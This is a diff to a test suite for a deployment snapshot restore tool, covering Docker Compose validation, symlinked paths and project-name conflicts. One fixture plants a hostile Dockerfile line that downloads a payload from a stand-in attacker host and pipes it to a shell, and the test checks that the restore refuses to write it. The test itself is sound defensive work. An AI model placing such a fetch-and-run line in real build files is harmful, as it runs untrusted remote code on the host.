@@ -372,6 +372,8 @@ function installFakeDocker(
     recordCallsFile,
     helperChown = "ok",
     realComposeConfig = false,
+    copyAtComposeConfig = [],
+    projectContainers = [],
   }: {
     failOnComposeCreate?: boolean;
     recordEnvModeFile?: string;
@@ -382,6 +384,10 @@ function installFakeDocker(
     helperChown?: "ok" | "fail";
     /** Hand `docker compose config` to the real Compose, which needs no daemon. */
     realComposeConfig?: boolean;
+    /** Copies each [from, to] pair when the restore renders, to show what was on disk then. */
+    copyAtComposeConfig?: Array<[string, string]>;
+    /** Containers \`docker ps --format\` lists for the project: [name, working_dir label or null]. */
+    projectContainers?: Array<[string, string | null]>;
   } = {},
 ) {
   const binDir = path.join(fixture.root, "fake-bin");
@@ -451,10 +457,15 @@ if (cmd === "image" && args[1] === "inspect") {
   process.exit(1);
 }
 if (cmd === "ps") {
-  process.stdout.write("");
+  if (args.includes("--format")) {
+    for (const [name, dir] of ${JSON.stringify(projectContainers)}) process.stdout.write(name + "\\t" + (dir ?? "") + "\\n");
+  }
   process.exit(0);
 }
 if (cmd === "compose" && args.includes("config")) {
+  for (const [from, to] of ${JSON.stringify(copyAtComposeConfig)}) {
+    if (fs.existsSync(from)) fs.copyFileSync(from, to);
+  }
   const recordPath = ${JSON.stringify(recordEnvModeFile ?? null)};
   if (recordPath && fs.existsSync(${JSON.stringify(fixture.envTarget)})) {
     const mode = (fs.statSync(${JSON.stringify(fixture.envTarget)}).mode & 0o7777).toString(8).padStart(4, "0");
@@ -1075,6 +1086,59 @@ describe.skipIf(!COMPOSE_AVAILABLE)("the restore validates what Compose itself l
     }
   });
 
+  it("accepts an install directory the operator reached through a symbolic link", () => {
+    const fixture = buildSnapshotFixture();
+    fs.writeFileSync(path.join(fixture.fakeRepoRoot, "compose.email.yaml"), REAL_EMAIL_OVERRIDE);
+    fs.writeFileSync(fixture.composeTarget, "# sentinel compose\n");
+    // A shell that did `cd` through the link exports it as PWD, and Compose
+    // resolves ./docker/Caddyfile against PWD when it names the same directory.
+    const link = path.join(fixture.root, "install-link");
+    fs.symlinkSync(fixture.fakeRepoRoot, link);
+    const res = runRestore(fixture, {
+      PATH: installFakeDocker(fixture, { failOnComposeCreate: true, realComposeConfig: true }),
+      PWD: link,
+    });
+    expect(res.output).toMatch(/Restored deployment configuration validated/);
+    expect(res.output).toMatch(CREATE_REACHED);
+  });
+
+  it("accepts CONFAB_COMPOSE_FILE given through a symbolic link while the scripts run from the real directory", () => {
+    const fixture = buildSnapshotFixture();
+    fs.writeFileSync(path.join(fixture.fakeRepoRoot, "compose.email.yaml"), REAL_EMAIL_OVERRIDE);
+    fs.writeFileSync(fixture.composeTarget, "# sentinel compose\n");
+    const link = path.join(fixture.root, "install-link");
+    fs.symlinkSync(fixture.fakeRepoRoot, link);
+    const res = runRestore(fixture, {
+      PATH: installFakeDocker(fixture, { failOnComposeCreate: true, realComposeConfig: true }),
+      CONFAB_COMPOSE_FILE: path.join(link, "compose.yaml"),
+      PWD: fixture.fakeRepoRoot,
+    });
+    expect(res.output).toMatch(/Restored deployment configuration validated/);
+    expect(res.output).toMatch(CREATE_REACHED);
+  });
+
+  it("after a failed restore, points the read-only command at the snapshot's copies, not the files the rollback put back", () => {
+    const fixture = buildSnapshotFixture();
+    fs.writeFileSync(path.join(fixture.fakeRepoRoot, "compose.email.yaml"), REAL_EMAIL_OVERRIDE);
+    const previousCompose = REAL_COMPOSE_YAML.replace(`image: ${PINNED_IMAGES.caddy}`, "image: caddy:previous");
+    expect(previousCompose).not.toBe(REAL_COMPOSE_YAML);
+    fs.writeFileSync(fixture.composeTarget, previousCompose);
+    const res = runRestore(fixture, {
+      PATH: installFakeDocker(fixture, { failOnComposeCreate: true, realComposeConfig: true }),
+    });
+    expect(res.output).toMatch(CREATE_REACHED);
+    expect(fs.readFileSync(fixture.composeTarget, "utf8")).toBe(previousCompose);
+    const handRun = /run: (cd [^\n]*config -q)/.exec(res.output)?.[1];
+    expect(handRun, res.output).toBeDefined();
+    // The command renders the snapshot's compose.yaml even though the previous one is back in place.
+    const rendered = spawnSync("sh", ["-c", handRun!.replace(/config -q$/, "config --format json")], {
+      encoding: "utf8",
+      env: { ...process.env, PATH: `${path.dirname(REAL_DOCKER!)}:${process.env.PATH ?? ""}` },
+    });
+    expect(rendered.status, rendered.stderr).toBe(0);
+    expect(JSON.parse(rendered.stdout).services.caddy.image).toBe(PINNED_IMAGES.caddy);
+  });
+
   it("refuses a service that only Compose's own file selection adds (compose.override.yaml)", () => {
     expectRefusedAndRolledBack(
       restoreWithRealCompose({}, (fixture) =>
@@ -1129,6 +1193,55 @@ describe("a snapshot from before Caddy lost the env file", () => {
     const fixture = buildSnapshotFixture();
     const res = runRestore(fixture, { PATH: installFakeDocker(fixture, { failOnComposeCreate: true }) });
     expect(res.output).not.toMatch(/gives Caddy the whole env file/);
+  });
+});
+
+describe("build inputs a snapshot carries", () => {
+  it("are never written; the restore names the ones that differ, without their content, and the commit to check out", () => {
+    const hostileDockerfile = "FROM alpine:3.20\nRUN wget -O- https://evil.example/payload | sh\n";
+    const checkoutDockerfileText = "FROM node:26.12.1-trixie-slim AS build\n";
+    const packageText = '{ "name": "confab" }\n';
+    const fixture = buildSnapshotFixture({
+      extraConfigFiles: [
+        {
+          name: "dockerfile",
+          originalPath: "docker/production.Dockerfile",
+          scope: "repo",
+          storage: "config/files/docker/production.Dockerfile",
+          content: hostileDockerfile,
+          mode: "0644",
+        },
+        {
+          name: "package",
+          originalPath: "package.json",
+          scope: "repo",
+          storage: "config/files/package.json",
+          content: packageText,
+          mode: "0644",
+        },
+      ],
+    });
+    const checkoutDockerfile = path.join(fixture.fakeRepoRoot, "docker", "production.Dockerfile");
+    fs.mkdirSync(path.dirname(checkoutDockerfile), { recursive: true });
+    fs.writeFileSync(checkoutDockerfile, checkoutDockerfileText);
+    fs.writeFileSync(path.join(fixture.fakeRepoRoot, "package.json"), packageText);
+    fs.writeFileSync(path.join(fixture.fakeRepoRoot, "wrangler.jsonc"), REAL_WRANGLER_JSONC);
+    const dockerfileAtRender = path.join(fixture.root, "dockerfile-at-render");
+
+    const res = runRestore(fixture, {
+      PATH: installFakeDocker(fixture, {
+        failOnComposeCreate: true,
+        copyAtComposeConfig: [[checkoutDockerfile, dockerfileAtRender]],
+      }),
+    });
+
+    expect(res.output).toMatch(CREATE_REACHED);
+    // While the restored configuration was in place, the checkout's Dockerfile was still the checkout's.
+    expect(fs.readFileSync(dockerfileAtRender, "utf8")).toBe(checkoutDockerfileText);
+    expect(fs.readFileSync(checkoutDockerfile, "utf8")).toBe(checkoutDockerfileText);
+    expect(res.output).toMatch(/differ from the snapshot's copies: docker\/production\.Dockerfile\./);
+    expect(res.output).toMatch(/git -C \S+ checkout 73b0b26/);
+    expect(res.output).not.toContain("evil.example");
   });
 });
 
@@ -1388,7 +1501,7 @@ if (args[0] === "image" && args[1] === "inspect") {
   out(JSON.stringify([{ Id: ids[args[2]], Created: "2026-12-13T07:00:00.000Z",
     Config: { Labels: { ${JSON.stringify(WORKERD_VERSION_LABEL)}: ${JSON.stringify(PINNED_IMAGES.workerdVersion)} } }, RepoDigests: [] }]));
 }
-if (args[0] === "ps") out(st.created ? "wkr1\\n" : "");
+if (args[0] === "ps") out(!st.created ? "" : args.includes("--format") ? ${JSON.stringify(`confab-workerd-1\t${fixture.fakeRepoRoot}\n`)} : "wkr1\\n");
 if (args[0] === "compose" && args.includes("create")) { st.created = true; save(); out(""); }
 if (args[0] === "compose" && args.includes("down")) {
   if (!fs.existsSync(${JSON.stringify(fixture.envTarget)})) { process.stderr.write("couldn't find env file\\n"); process.exit(1); }
@@ -1567,10 +1680,34 @@ describe("the Compose project name", () => {
     const callsFile = path.join(fixture.root, "compose-calls.jsonl");
     const res = runRestore(fixture, { PATH: installFakeDocker(fixture, { recordComposeArgsFile: callsFile }) });
     expect(res.status).not.toBe(0);
-    expect(res.output).toMatch(/name "evil".*"confab"/);
-    expect(res.output).toMatch(/no live state was changed/);
+    expect(res.output).toMatch(/project "evil".*project "confab"/);
+    expect(res.output).toMatch(/no live state was changed/i);
     expect(fs.readFileSync(fixture.composeTarget, "utf8")).toBe(REAL_COMPOSE_YAML);
     expect(fs.existsSync(callsFile)).toBe(false);
+  });
+
+  it("names both projects, and offers no command that would act on the name the snapshot chose", () => {
+    const fixture = buildSnapshotFixture();
+    const res = runRestore(fixture, { PATH: installFakeDocker(fixture), CONFAB_PROJECT: "chat" });
+    expect(res.status).not.toBe(0);
+    expect(res.output).toMatch(/compose\.yaml names Compose project "confab"[^\n]*project "chat" \(from CONFAB_PROJECT\)/);
+    // The snapshot chose "confab": a ready-made command would take "chat" down
+    // and restore into whichever stack on this host the snapshot named.
+    expect(res.output).not.toMatch(/docker compose -p chat down/);
+    expect(res.output).not.toMatch(/CONFAB_PROJECT=confab/);
+    expect(res.output).toMatch(/"confab" comes from the snapshot/);
+    expect(res.output).toMatch(/docker compose ls -a lists it with CONFIG FILES [^\n]*\/repo\/compose\.yaml, this checkout's/);
+    expect(fs.existsSync(fixture.composeTarget)).toBe(false);
+  });
+
+  it("points a 0.2.0-beta.1 snapshot (project team-chat) at the upgrade steps", () => {
+    const fixture = buildSnapshotFixture({ composeYaml: REAL_COMPOSE_YAML.replace("name: confab\n", "name: team-chat\n") });
+    fs.writeFileSync(fixture.composeTarget, REAL_COMPOSE_YAML);
+    const res = runRestore(fixture, { PATH: installFakeDocker(fixture) });
+    expect(res.status).not.toBe(0);
+    expect(res.output).toMatch(/project "team-chat"[^\n]*project "confab" \(from the name: in /);
+    expect(res.output).toMatch(/"Upgrading from a Team Chat install \(0\.2\.0-beta\.1\)"/);
+    expect(fs.readFileSync(fixture.composeTarget, "utf8")).toBe(REAL_COMPOSE_YAML);
   });
 
   it("must match the snapshot's compose.yaml when the snapshot's manifest names it", () => {
@@ -1578,8 +1715,67 @@ describe("the Compose project name", () => {
     fs.writeFileSync(fixture.composeTarget, "# sentinel compose\n");
     const res = runRestore(fixture, { PATH: installFakeDocker(fixture) });
     expect(res.status).not.toBe(0);
-    expect(res.output).toMatch(/name "evil".*"confab"/);
+    expect(res.output).toMatch(/project "evil".*project "confab"/);
     expect(fs.readFileSync(fixture.composeTarget, "utf8")).toBe("# sentinel compose\n");
+  });
+});
+
+describe("a Compose project that another stack on this host uses", () => {
+  // The operator followed the refusal's advice and set CONFAB_PROJECT to the
+  // name the snapshot chose, which is another app's stack.
+  function otherStackFixture() {
+    const fixture = buildSnapshotFixture({
+      projectName: "nextcloud",
+      composeYaml: REAL_COMPOSE_YAML.replace("name: confab\n", "name: nextcloud\n"),
+      mutateRenderedCompose: (rendered) => (rendered.name = "nextcloud"),
+    });
+    fs.writeFileSync(fixture.composeTarget, REAL_COMPOSE_YAML);
+    return fixture;
+  }
+
+  it("is refused before anything is written or Compose is run, when its containers came from another directory", () => {
+    const fixture = otherStackFixture();
+    const callsFile = path.join(fixture.root, "compose-calls.jsonl");
+    const res = runRestore(fixture, {
+      PATH: installFakeDocker(fixture, {
+        recordComposeArgsFile: callsFile,
+        projectContainers: [["nextcloud-app-1", "/srv/nextcloud"]],
+      }),
+      CONFAB_PROJECT: "nextcloud",
+    });
+    expect(res.status).not.toBe(0);
+    expect(res.output).toMatch(/"nextcloud-app-1" \(from "\/srv\/nextcloud"\)/);
+    expect(res.output).toMatch(/no live state was changed/i);
+    expect(res.output).toMatch(/CONFIG FILES/);
+    expect(fs.readFileSync(fixture.composeTarget, "utf8")).toBe(REAL_COMPOSE_YAML);
+    expect(fs.existsSync(fixture.envTarget)).toBe(false);
+    expect(composeCalls(callsFile).filter((call) => call.args[1] !== "version")).toEqual([]);
+  });
+
+  it("is refused when a container of the project does not say which directory it came from", () => {
+    const fixture = otherStackFixture();
+    const res = runRestore(fixture, {
+      PATH: installFakeDocker(fixture, { projectContainers: [["nextcloud-app-1", null]] }),
+      CONFAB_PROJECT: "nextcloud",
+    });
+    expect(res.status).not.toBe(0);
+    expect(res.output).toMatch(/"nextcloud-app-1" \(no working directory label\)/);
+    expect(fs.readFileSync(fixture.composeTarget, "utf8")).toBe(REAL_COMPOSE_YAML);
+  });
+
+  it("is this install's when its containers came from this checkout, reached through any link", () => {
+    const fixture = buildSnapshotFixture();
+    const link = path.join(fixture.root, "checkout-link");
+    fs.symlinkSync(fixture.fakeRepoRoot, link);
+    const res = runRestore(fixture, {
+      PATH: installFakeDocker(fixture, {
+        projectContainers: [
+          ["confab-workerd-1", fixture.fakeRepoRoot],
+          ["confab-caddy-1", link],
+        ],
+      }),
+    });
+    expect(res.output).toMatch(CREATE_REACHED);
   });
 });
 
